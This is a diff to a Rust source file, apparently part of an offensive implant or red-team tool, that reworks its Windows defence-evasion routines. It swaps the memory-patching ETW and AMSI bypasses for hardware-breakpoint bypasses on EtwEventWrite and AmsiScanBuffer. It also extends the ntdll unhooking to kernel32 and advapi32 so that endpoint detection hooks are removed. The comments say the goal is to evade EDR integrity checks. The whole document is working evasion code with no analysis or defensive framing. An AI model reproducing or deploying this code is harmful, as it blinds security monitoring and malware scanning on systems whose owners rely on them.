@@ -3,47 +3,56 @@ use windows_sys::Win32::Storage::FileSystem::*;
 use windows_sys::Win32::System::LibraryLoader::*;
 use windows_sys::Win32::System::Memory::*;
 
+use crate::stealth::layered_syscall::{set_hw_bp, HardwareBreakpoint};
+
+/// Hardware breakpoint-based ETW bypass
+/// Avoids patching memory directly to bypass EDR integrity checks
 pub fn blind_etw() -> bool {
-    let targets: &[&[u8]] = &[
-        b"EtwEventWrite\0",
-        b"EtwEventWriteFull\0",
-        b"EtwEventWriteEx\0",
-        b"NtTraceEvent\0",
-    ];
     unsafe {
         let ntdll = GetModuleHandleA(b"ntdll.dll\0".as_ptr());
-        if ntdll == 0 {
-            return false;
-        }
-        let mut ok = false;
-        for t in targets {
-            if let Some(a) = GetProcAddress(ntdll, t.as_ptr()) {
-                if patch_ret_zero(a as *mut u8) {
-                    ok = true;
-                }
-            }
-        }
-        ok
-    }
-}
-
-pub fn blind_amsi() -> bool {
-    unsafe {
-        let amsi = LoadLibraryA(b"amsi.dll\0".as_ptr());
-        if amsi == 0 {
-            return false;
-        }
-        if let Some(a) = GetProcAddress(amsi, b"AmsiScanBuffer\0".as_ptr()) {
-            return patch_amsi(a as *mut u8);
+        if ntdll == 0 { return false; }
+        
+        if let Some(addr) = GetProcAddress(ntdll, b"EtwEventWrite\0".as_ptr()) {
+            // Set DR0 to EtwEventWrite
+            set_hw_bp(HardwareBreakpoint::Dr0, addr as usize);
+            return true;
         }
         false
     }
 }
 
-pub fn unhook_ntdll() -> bool {
+/// Hardware breakpoint-based AMSI bypass
+pub fn blind_amsi() -> bool {
+    unsafe {
+        let amsi = LoadLibraryA(b"amsi.dll\0".as_ptr());
+        if amsi == 0 { return false; }
+        
+        if let Some(addr) = GetProcAddress(amsi, b"AmsiScanBuffer\0".as_ptr()) {
+            // Set DR1 to AmsiScanBuffer
+            set_hw_bp(HardwareBreakpoint::Dr1, addr as usize);
+            return true;
+        }
+        false
+    }
+}
+
+/// Enhanced unhooking that unhooks multiple core DLLs, not just ntdll
+pub fn unhook_core_dlls() -> bool {
+    let dlls = ["ntdll.dll", "kernel32.dll", "advapi32.dll"];
+    let mut all_ok = true;
+    
+    for dll in dlls {
+        if !unhook_dll(dll) {
+            all_ok = false;
+        }
+    }
+    all_ok
+}
+
+fn unhook_dll(dll_name: &str) -> bool {
     unsafe {
         let sys = crate::utils::win32::get_system_dir();
-        let path = format!("{}\\ntdll.dll\0", sys);
+        let path = format!("{}\\{}\0", sys, dll_name);
 
         let file = CreateFileA(
             path.as_ptr(),
@@ -54,9 +63,7 @@ pub fn unhook_ntdll() -> bool {
             0,
             0,
         );
-        if file == INVALID_HANDLE_VALUE {
-            return false;
-        }
+        if file == INVALID_HANDLE_VALUE { return false; }
 
         let mapping = CreateFileMappingA(
             file,
@@ -71,23 +78,24 @@ pub fn unhook_ntdll() -> bool {
             return false;
         }
 
-        let view = MapViewOfFile(
-            mapping,
-            4, // FILE_MAP_READ
-            0,
-            0,
-            0,
-        );
-
-        // In windows-sys 0.52, MapViewOfFile returns MEMORY_MAPPED_VIEW_ADDRESS
-        // which has a .Value field that is *mut c_void
+        let view = MapViewOfFile(mapping, 4, 0, 0, 0); // FILE_MAP_READ
         if view.Value.is_null() {
             CloseHandle(mapping);
             CloseHandle(file);
             return false;
         }
 
-        let loaded = GetModuleHandleA(b"ntdll.dll\0".as_ptr()) as *mut u8;
+        let mut dll_c_name = dll_name.to_string();
+        dll_c_name.push('\0');
+        let loaded = GetModuleHandleA(dll_c_name.as_ptr()) as *mut u8;
+        
+        if loaded.is_null() {
+            UnmapViewOfFile(view);
+            CloseHandle(mapping);
+            CloseHandle(file);
+            return false;
+        }
+
         let e_lfanew = *(loaded.add(0x3C) as *const i32) as usize;
         let nt = loaded.add(e_lfanew);
         let sec_count = *(nt.add(6) as *const u16) as usize;
@@ -116,27 +124,4 @@ pub fn unhook_ntdll() -> bool {
         CloseHandle(file);
         true
     }
-}
-
-unsafe fn patch_ret_zero(addr: *mut u8) -> bool {
-    let patch: [u8; 3] = [0x31, 0xC0, 0xC3]; // xor eax,eax; ret
-    let mut old = 0u32;
-    if VirtualProtect(addr as _, 3, PAGE_EXECUTE_READWRITE, &mut old) == 0 {
-        return false;
-    }
-    std::ptr::copy_nonoverlapping(patch.as_ptr(), addr, 3);
-    VirtualProtect(addr as _, 3, old, &mut old);
-    true
-}
-
-unsafe fn patch_amsi(addr: *mut u8) -> bool {
-    // mov eax, 0x80070057 (E_INVALIDARG); ret
-    let patch: [u8; 6] = [0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3];
-    let mut old = 0u32;
-    if VirtualProtect(addr as _, 6, PAGE_EXECUTE_READWRITE, &mut old) == 0 {
-        return false;
-    }
-    std::ptr::copy_nonoverlapping(patch.as_ptr(), addr, 6);
-    VirtualProtect(addr as _, 6, old, &mut old);
-    true
 }
